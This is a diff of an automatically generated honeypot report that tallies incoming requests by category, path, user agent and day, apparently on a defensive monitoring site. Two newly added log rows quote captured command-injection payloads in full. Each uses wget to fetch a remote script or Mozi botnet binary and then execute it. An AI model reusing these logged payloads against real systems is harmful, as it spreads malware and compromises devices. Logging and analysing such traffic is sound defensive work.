@@ -3,7 +3,7 @@ Source addresses are cut to their network. Request bodies and headers are not li
 
 # Honeypot report
 
-Requests: 766. Unreadable lines: 0.
+Requests: 770. Unreadable lines: 0.
 
 ## Bait chain
 
@@ -13,6 +13,10 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 
 | Time (UTC) | Network | Method | Path | Category |
 |---|---|---|---|---|
+| 2027-01-01T04:37:27 | 192.248.150.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T04:35:55 | 199.58.180.0/24 | `GET` | `/shell?cd+/tmp;wget+http://78.154.103.x:13751/panel.sh+-O-?+sh` | Command injection |
+| 2027-01-01T04:35:21 | 153.117.13.0/24 | `` | `27;wget%20http://%s:%d/Mozi.m%20-O%20->%20/tmp/Mozi.m;chmod%20777%20/tmp/Mozi.m;` | Command injection |
+| 2027-01-01T04:33:21 | 52.248.43.0/24 | `GET` | `/druid/index.html` | Self-identified scanner |
 | 2027-01-01T04:02:49 | 20.65.169.0/24 | `GET` | `/` | Self-identified scanner |
 | 2027-01-01T03:42:48 | 66.228.40.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T03:30:57 | 201.79.158.0/24 | `GET` | `/favicon.ico` | Home page visit |
@@ -29,10 +33,6 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | 2027-01-01T02:10:08 | 190.2.145.0/24 | `GET` | `/admin/assets/images/support.png` | CMS or admin probe |
 | 2027-01-01T02:10:08 | 190.2.145.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T02:10:03 | 190.2.145.0/24 | `GET` | `/admin/config.php` | CMS or admin probe |
-| 2027-01-01T02:09:50 | 216.25.90.0/24 | `` | `???????????????P8I?2?????(?4.-?!M???i??Y?????h?????/?+?0?,?????'?#?????(?$???` | TLS on the HTTP port |
-| 2027-01-01T02:09:50 | 216.25.90.0/24 | `` | `??????????????V?>/qs'<???V~???9^???7??????? ??_?;????_%??34???????'?????'????&?+` | TLS on the HTTP port |
-| 2027-01-01T02:09:15 | 104.152.52.0/24 | `GET` | `/` | Home page visit |
-| 2027-01-01T02:09:15 | 104.152.52.0/24 | `` | `????????????k??????0?.???aH????-sf??????o?? VR<????3?61=???;?p??.?&?@?t??6v????+` | TLS on the HTTP port |
 
 ## Attack categories
 
@@ -40,23 +40,23 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 |---|---|
 | Secret hunting (T1552.001) | 208 |
 | Other scan (T1595) | 154 |
-| Home page visit (T1595) | 135 |
+| Home page visit (T1595) | 136 |
 | CMS or admin probe (T1595.003) | 68 |
-| Self-identified scanner (T1595) | 61 |
+| Self-identified scanner (T1595) | 62 |
 | Product fingerprinting (T1595.002) | 46 |
 | TLS on the HTTP port (T1595) | 39 |
 | Other protocol probe (T1595) | 30 |
 | MCP server probe (T1595.003) | 12 |
 | RDP probe (T1595) | 6 |
+| Command injection (T1190) | 4 |
 | Open proxy check (T1090) | 3 |
-| Command injection (T1190) | 2 |
 | Path traversal (T1190) | 2 |
 
 ## Top paths
 
 | Path | Requests |
 |---|---|
-| `/` | 158 |
+| `/` | 159 |
 | `/boaform/adminformLogout//boaform/admin/login.asp` | 24 |
 | `/favicon.ico` | 24 |
 | `/api/v1/version` | 10 |
@@ -77,10 +77,10 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | User agent | Requests |
 |---|---|
 | `Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)` | 413 |
-| `-` | 99 |
+| `-` | 100 |
 | `Mozilla/5.0` | 51 |
 | `Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gec` | 35 |
-| `Mozilla/5.0 zgrab/0.x` | 26 |
+| `Mozilla/5.0 zgrab/0.x` | 27 |
 | `Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)` | 23 |
 | `Go-http-client/1.1` | 10 |
 | `Mozilla/5.0 (compatible; AssetCollector/0.1)` | 10 |
@@ -118,5 +118,5 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 |---|---|
 | 2026-12-31 | 652 |
 | 2026-12-30 | 72 |
-| 2027-01-01 | 42 |
+| 2027-01-01 | 46 |
 
